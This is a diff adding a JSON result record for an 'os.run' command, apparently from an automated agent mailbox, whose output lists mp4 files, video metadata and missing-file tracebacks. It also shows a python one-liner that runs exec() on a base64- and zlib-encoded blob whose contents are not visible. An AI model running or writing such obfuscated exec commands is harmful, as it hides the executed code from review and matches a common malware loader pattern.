@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261204-pv3-001",
+  "replyTo": "task-20261204-pv3-001",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-04T13:58:01.227073+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eJydVFtvmzAUfudXWLwAGphLSJSkQprWVVu1qqp62R6aCjlwAG9ge7Yhy9QfP5PLFnXVHoaUk8O5+XznO8aineBSI9WvheQFKGXdPlyjDEnbtq1WoaAlKJSc6/ALYR9uQt5r0WuFnpEmtEXBzDr1DsCGcE1ZKLa64QwFBbKtSvIO3VxeocNZlx2pwfr74D8qlj1zH52q6gTUju8E21G0vG5hgNboICWXo00pIxOcjDo14pVWw02dJ1Eyi5MozePJdJYu8lk1iedz3Il0TKwk6UAtB6PH4/tQGakK0kIWljCErG/HQ0PdibBTMq/wV1E7T55lsFWm5TWgYEC7nlCgGr7JgWlJQaGKy47orOwl0ZSzpdISSJcVvIQi11sB/oaWuvEboHWjUcArVEJF+lZnbJPFr03+33D+n41sp2AugLkvoXpnJhrrpu/WzLDuukkc+ebn7R2KDHCSozrStrs8H33vSUv1NkunPuJC047+hOxe9uAdF4CrMyQkZdp17kwCV1gQ3eAatDKxr5b1xsnvMU12oA6l1kTBLD07VHs3S5+dN3sbXs9SYOPY3RcAT5p15NrxsCGodD0PG4bGcM+zrfEqGFqQUo2rCkmF9pGBAoaRLJ5H3tJC5pHm1rxcYduk2L4dUNuX9vly9aBAqpUg246wFTbOFS1zKJPpNF6McdyIO7M6hf7Ilf4E2/MGim+U1RnjR/85ZwwKfX9oIImMbST9bbxI8WKC0zmOk6nto32rT0bRJWXZSW/vLz5fP1xd+aggQvcS8v1u7Ygx0ODHb/VwyOHf2wHdz1diU9bYHpfxLIqip72PVmjnMJdheaT14vbWEHs0PwaTKFqa8HGa5lvjWb8Aag14XQ==')).decode())\n-rw-r--r--  1 root root 10181002 Dec  4 13:05 wg_20261204_125934_70d243.mp4\n-rw-r--r--  1 root root  9748042 Dec  4 13:26 wg_20261204_132525_cd9eeb.mp4\n-rw-r--r--  1 root root 10675706 Dec  4 13:37 wg_20261204_133152_fde335.mp4\n-rw-r--r--  1 root root 10787059 Dec  4 13:50 wg_20261204_134927_24dfdb.mp4\n-rw-r--r--  1 root root 10378833 Dec  4 13:50 wg_20261204_134927_2f3605.mp4\n-rw-r--r--  1 root root  9253891 Dec  4 13:57 wg_20261204_135649_6f3188.mp4\ncodec_type=video\nwidth=704\nheight=1280\ncodec_type=audio\nduration=5.041667\n\nERR   fp = builtins.open(filename, \"rb\")\n         ^^^^^^^^^^^^^^^^^^^^^^^^^^^^^\nFileNotFoundError: [Errno 2] No such file or directory: '/tmp/msr_f.jpg'\nTraceback (most recent call last):\n  File \"<string>\", line 1, in <module>\nFileNotFoundError: [Errno 2] No such file or directory: '/tmp/msr_small.jpg'\n\n",
+    "stderr": "",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261204-172801.log",
+    "duration_ms": 4221,
+    "success": true
+  }
+}
